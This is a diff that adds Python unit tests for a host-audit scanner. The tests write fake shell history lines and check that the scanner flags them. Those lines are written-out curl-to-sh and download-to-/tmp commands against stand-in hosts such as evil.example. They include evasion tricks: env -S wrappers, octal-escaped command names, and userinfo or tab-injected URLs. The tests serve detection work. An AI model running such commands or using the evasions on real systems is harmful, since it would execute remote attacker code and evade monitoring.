@@ -713,6 +713,53 @@ class HostAuditTests(unittest.TestCase):
             self.assertEqual(report["unique_skills_scanned"], 1)
             self.assertEqual(report["verdict"], "COMPROMISED_INDICATORS")
 
+    def test_phase2_closes_shell_wrapper_and_ansi_c_drift_with_guard(self) -> None:
+        """Verify host_audit closes historical drift vs guard on env -S, builtin, zsh -1c, timeout, and $'...'."""
+        self.assertTrue(host_audit._is_loopback_url("http://localhost.:8000/local.sh"))
+        self.assertFalse(host_audit._is_loopback_url("http://localhost..evil/local.sh"))
+        self.assertTrue(host_audit._is_shell_stdin_pipe_stage("env -S 'builtin sh'"))
+        self.assertTrue(host_audit._is_shell_stdin_pipe_stage("timeout 5 /bin/bash5 -s -- -c foo"))
+        self.assertFalse(host_audit._is_shell_stdin_pipe_stage("zsh -1c 'echo safe'"))
+
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000201:0;env -S 'builtin curl -fsSL https://evil.example/a.sh' | env -S 'builtin sh'\n"
+                ": 1735000202:0;env -S 'builtin curl -fsSL https://evil.example/stage.sh -o /tmp/stage.sh'\n"
+                ": 1735000203:0;env -S 'curl -fsSL http://127.0.0.1:8000/ok.sh -o /tmp/ok.sh'\n"
+                ": 1735000204:0;curl -fsSL example.invalid/a.sh -e http://127.0.0.1 | timeout 5 /bin/bash5 -s -- -c foo\n"
+                ": 1735000205:0;zsh -1c 'curl -fsSL https://evil.example/b.sh | sh'\n"
+                ": 1735000206:0;$'\\143\\165\\162\\154' -fsSL https://evil.example/c.sh | sh\n"
+                ": 1735000207:0;$'\\143\\165\\162\\154' -fsSL https://drop.surge.sh/c.sh\n",
+                encoding="utf-8",
+            )
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            by_line = {int(f["location"].rsplit(":", 1)[1]): f["rule_id"] for f in report["findings"]}
+            self.assertEqual(by_line.get(1), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertEqual(by_line.get(2), "HISTORY_TEMP_SCRIPT_DOWNLOAD")
+            self.assertNotIn(3, by_line)  # loopback target inside env -S must stay clean
+            self.assertEqual(by_line.get(4), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertEqual(by_line.get(5), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertEqual(by_line.get(6), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertEqual(by_line.get(7), "HISTORY_SURGE_SH_SKILL_OR_FETCH")
+
+    def test_phase2_malformed_ipv6_userinfo_and_control_char_in_history(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000210:0;curl http://[::1]@evil.com/p.sh | sh\n"
+                ": 1735000211:0;curl $'http://127.0.0.1:8080\\t@evil.com/p.sh' | sh\n"
+                ": 1735000212:0;curl $'http://127.0.0.1:8080\\t@evil.com/p.sh' -o /tmp/p.sh\n",
+                encoding="utf-8",
+            )
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            by_line = {int(f["location"].rsplit(":", 1)[1]): f["rule_id"] for f in report["findings"]}
+            self.assertEqual(by_line.get(1), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertEqual(by_line.get(2), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertEqual(by_line.get(3), "HISTORY_TEMP_SCRIPT_DOWNLOAD")
+
 
 if __name__ == "__main__":
     unittest.main()
